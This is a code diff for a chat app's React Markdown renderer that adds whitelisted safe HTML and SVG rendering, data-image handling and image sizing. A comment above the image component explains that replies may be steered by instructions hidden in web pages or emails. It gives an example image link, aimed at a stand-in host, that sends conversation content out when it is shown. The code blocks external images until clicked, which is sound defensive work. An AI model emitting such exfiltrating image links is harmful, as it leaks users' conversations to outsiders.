@@ -7,7 +7,7 @@ import remarkMath from "remark-math";
 import remarkCjkFriendly from "remark-cjk-friendly";
 import { useCopyFeedback } from "../lib/useCopyFeedback";
 import { Check, Copy, Maximize2, NotebookPen, WrapText } from "lucide-react";
-import { HtmlFrame, HtmlViewer, SvgImage, looksLikeHtml, looksLikeSvg, svgPage } from "../ui/HtmlPreview";
+import { HtmlFrame, HtmlViewer, InlineSvgFigure, SvgImage, looksLikeHtml, looksLikeSvg, svgPage } from "../ui/HtmlPreview";
 import { ClipContext } from "../lib/clipContext";
 import { clipCode, clipLabel, defaultClipName } from "../lib/clip";
 import { SaveToNote } from "../ui/notes/SaveToNote";
@@ -16,9 +16,11 @@ import { splitBlocksIncremental, type IncrementalSplitState } from "./split";
 import { highlight, cachedHighlight } from "./highlight";
 import { rehypeListNumbers } from "./listNumbers";
 import { rehypeTableCells } from "./tableCells";
+import { remarkSafeHtml } from "./safeHtml";
 import { NOTE_HREF, remarkWikiLinks } from "./wikilinks";
 import { linkKind } from "./links";
 import { renderMermaid } from "./mermaid";
+import { extractSvgDimensions, normalizeSvgSource, safeMediaHref, type SafeAlign } from "../../src/notes/safeHtml";
 import { FILE_HREF, fileHref, fileRef, findFile, isImageFile, type NamedFile } from "../lib/chatFiles";
 import { tableHost } from "../lib/tables";
 import { openNoteLink } from "../ui/notes/openNoteLink";
@@ -35,8 +37,8 @@ export const MarkdownHost = createContext<{ /** 完整文档的阅读（不是�
 /// 对话里的文件：回复和 .md 文件里写到的文件名在这里找。open 打开它；image 把图片显示在原位
 export const MarkdownFiles = createContext<{ files: readonly NamedFile[]; open: (f: NamedFile & { remoteKey?: string | null }) => void; image: (f: NamedFile, alt: string) => ReactNode; inlinePreview?: boolean } | null>(null);
 
-/// Markdown 渲染：GFM（表格、任务列表、删除线、自动链接）+ 公式（KaTeX）+ 代码高亮（Shiki，按需加载）+ [[笔记]] 链接。
-/// 不渲染原始 HTML（react-markdown 默认行为），链接只允许 http(s)/mailto 等安全协议。
+/// Markdown 渲染：GFM（表格、任务列表、删除线、自动链接）+ 公式（KaTeX）+ 代码高亮（Shiki，按需加载）+ [[笔记]] 链接 + 白名单安全 HTML/SVG。
+/// 仅放行 safeHtml.ts 定义的安全标签，SVG 始终经 <img> 隔离渲染，不执行脚本。
 // 公式渲染（KaTeX，约 75 kB gzip）只在正文里真的有公式时才下载；大多数对话用不到。
 // 下载完之前公式先按原样显示，完成后重画一次
 type RehypePlugin = typeof import("rehype-katex").default;
@@ -72,7 +74,7 @@ export const Markdown = memo(function Markdown({ text, className }: { text: stri
   );
 });
 
-const REMARK = [remarkGfm, remarkCjkFriendly, [remarkMath, { singleDollarTextMath: true }], remarkWikiLinks] as NonNullable<Parameters<typeof ReactMarkdown>[0]["remarkPlugins"]>;
+const REMARK = [remarkGfm, remarkCjkFriendly, [remarkMath, { singleDollarTextMath: true }], remarkWikiLinks, remarkSafeHtml] as NonNullable<Parameters<typeof ReactMarkdown>[0]["remarkPlugins"]>;
 const REHYPE_PLAIN = [rehypeListNumbers, rehypeTableCells] as NonNullable<Parameters<typeof ReactMarkdown>[0]["rehypePlugins"]>;
 
 const Block = memo(function Block({ text, math }: { text: string; math: RehypePlugin | null }) {
@@ -80,11 +82,28 @@ const Block = memo(function Block({ text, math }: { text: string; math: RehypePl
   return <ReactMarkdown remarkPlugins={REMARK} rehypePlugins={rehype} components={components} urlTransform={keepFileLinks}>{text}</ReactMarkdown>;
 });
 
-/// sandbox:/…/报告.pdf 这类地址默认会被去掉：留下文件名，好找到对话里的那个文件
+/// sandbox:/…/报告.pdf 这类地址默认会被去掉：留下文件名，好找到对话里的那个文件；同时保留安全的 data:image base64 图片
 const keepFileLinks = (url: string) => {
   const name = /^(sandbox|file|attachment):/i.test(url) ? fileRef(url) : null;
-  return name ? fileHref(name) : defaultUrlTransform(url);
+  if (name) return fileHref(name);
+  if (/^data:image\//i.test(url.trim())) return safeMediaHref(url) ?? "";
+  return defaultUrlTransform(url);
 };
+
+function InlineSvgSpan({ svg, title }: { svg: string; title?: string }) {
+  const normalized = useMemo(() => normalizeSvgSource(svg) ?? svg, [svg]);
+  const dims = useMemo(() => extractSvgDimensions(normalized), [normalized]);
+  const src = useMemo(() => URL.createObjectURL(new Blob([normalized], { type: "image/svg+xml" })), [normalized]);
+  useEffect(() => () => URL.revokeObjectURL(src), [src]);
+  const style = dims.fluid
+    ? { width: dims.viewBoxWidth ? `${Math.min(Math.round(dims.viewBoxWidth), 960)}px` : "100%", maxWidth: "100%", height: "auto" }
+    : undefined;
+  return (
+    <span className="md-svg-inline">
+      <img src={src} alt={title || t("SVG 图")} width={dims.width ?? undefined} height={dims.height ?? undefined} style={style} />
+    </span>
+  );
+}
 
 const components: Components = {
   a: ({ href, children }) => {
@@ -99,9 +118,32 @@ const components: Components = {
     if (link.kind === "note") return <NoteLink target={link.target}>{children}</NoteLink>;
     return <a href={href} target="_blank" rel="noopener noreferrer nofollow">{children}</a>;
   },
+  figure: ({ node: _node, children, ...rest }) => {
+    const props = rest as Record<string, unknown>;
+    const svg = typeof props["data-safe-svg"] === "string" ? props["data-safe-svg"] : null;
+    if (svg) {
+      return (
+        <InlineSvgFigure
+          svg={svg}
+          title={typeof props["data-title"] === "string" ? props["data-title"] : undefined}
+          caption={typeof props["data-caption"] === "string" ? props["data-caption"] : undefined}
+          align={(typeof props["data-align"] === "string" ? props["data-align"] : null) as SafeAlign | null}
+        />
+      );
+    }
+    return <figure {...rest}>{children}</figure>;
+  },
+  span: ({ node: _node, children, ...rest }) => {
+    const props = rest as Record<string, unknown>;
+    const svg = typeof props["data-safe-svg"] === "string" ? props["data-safe-svg"] : null;
+    if (svg) {
+      return <InlineSvgSpan svg={svg} title={typeof props["data-title"] === "string" ? props["data-title"] : undefined} />;
+    }
+    return <span {...rest}>{children}</span>;
+  },
   table: ({ children, className, node }) => <MdTable className={className} rows={Number(node?.properties?.dataRows ?? 0)}>{children}</MdTable>,
   tbody: ({ children }) => <MdTableBody>{children}</MdTableBody>,
-  img: ({ src, alt }) => (typeof src === "string" ? <MdImage src={src} alt={alt ?? ""} /> : null),
+  img: ({ src, alt, width, height }) => (typeof src === "string" ? <MdImage src={src} alt={alt ?? ""} width={width} height={height} /> : null),
   // 代码块：```围起来的（无论有没有语言、几行）。直接取子元素 <code> 的 class 和内容
   pre: ({ children }) => {
     const el = (Array.isArray(children) ? children[0] : children) as ReactElement<{ className?: string; children?: ReactNode }>;
@@ -175,7 +217,7 @@ function NoteLink({ target, children }: { target: string; children?: ReactNode }
 
 /// 站内图片直接显示；外站图片点一下才加载。回复里的内容可能被网页、邮件里的指令左右，
 /// 外站图片地址能把对话内容带出去（![](https://x/?q=…) 一显示就发出请求）
-function MdImage({ src, alt }: { src: string; alt: string }) {
+function MdImage({ src, alt, width, height }: { src: string; alt: string; width?: string | number; height?: string | number }) {
   const [show, setShow] = useState(false);
   const image=useContext(MarkdownHost)?.image;
   const local = useContext(MarkdownFiles);
@@ -191,7 +233,8 @@ function MdImage({ src, alt }: { src: string; alt: string }) {
     const u = new URL(src, location.href);
     if (u.origin !== location.origin && u.protocol !== "data:" && u.protocol !== "blob:") host = u.hostname;
   } catch { return null; }
-  if (!host || show) return <img src={src} alt={alt} loading="lazy" referrerPolicy="no-referrer" />;
+  const style = width || height ? { ...(width ? { width: typeof width === "number" ? `${width}px` : width } : {}), ...(height ? { height: typeof height === "number" ? `${height}px` : height } : {}) } : undefined;
+  if (!host || show) return <img src={src} alt={alt} style={style} loading="lazy" referrerPolicy="no-referrer" />;
   return (
     <button type="button" className="md-image-blocked" onClick={() => setShow(true)} title={src}>
       {t("加载外部图片")}{alt ? `「${alt}」` : ""} · {host}
